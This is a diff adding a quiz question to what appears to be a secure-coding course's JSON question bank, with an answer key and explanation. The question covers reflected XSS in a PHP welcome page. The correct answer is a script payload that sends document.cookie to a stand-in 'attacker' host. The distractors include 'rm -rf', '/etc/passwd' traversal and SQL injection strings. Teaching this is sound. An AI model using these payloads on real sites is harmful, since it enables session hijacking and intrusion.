@@ -137,6 +137,19 @@
       ],
       "answer": 0,
       "explanation": "Lecture 4's sanitization rule (and Lecture 9's \"in practice\"): positively verify. A blacklist of `;` forgets `&&`, `|`, backticks, newlines... Running as root makes it worse; hiding is obscurity."
+    },
+    {
+      "type": "scq",
+      "question": "A page does `echo 'Welcome, ' . $_GET['userName'];`. Which URL makes the victim's browser send her cookie to the attacker?",
+      "options": [
+        "`welcome.php?userName=<script>location=\"http://attacker/submit?cookie=\"+document.cookie</script>`",
+        "`welcome.php?userName=; rm -rf`",
+        "`welcome.php?userName=../../etc/passwd`",
+        "`welcome.php?userName=admin' OR '1'='1`"
+      ],
+      "answer": 0,
+      "explanation": "Lecture 9, CWE-79 (XSS): the script is pasted into the page and runs in the victim's browser **as the trusted site**, so `document.cookie` is that site's cookie (session hijack). The others are command injection, path traversal and SQL injection, which do nothing here.",
+      "code": "$username = $_GET['userName'];   // no check!\necho '<div class=\"header\"> Welcome, ' . $username . '</div>';"
     }
   ]
 }
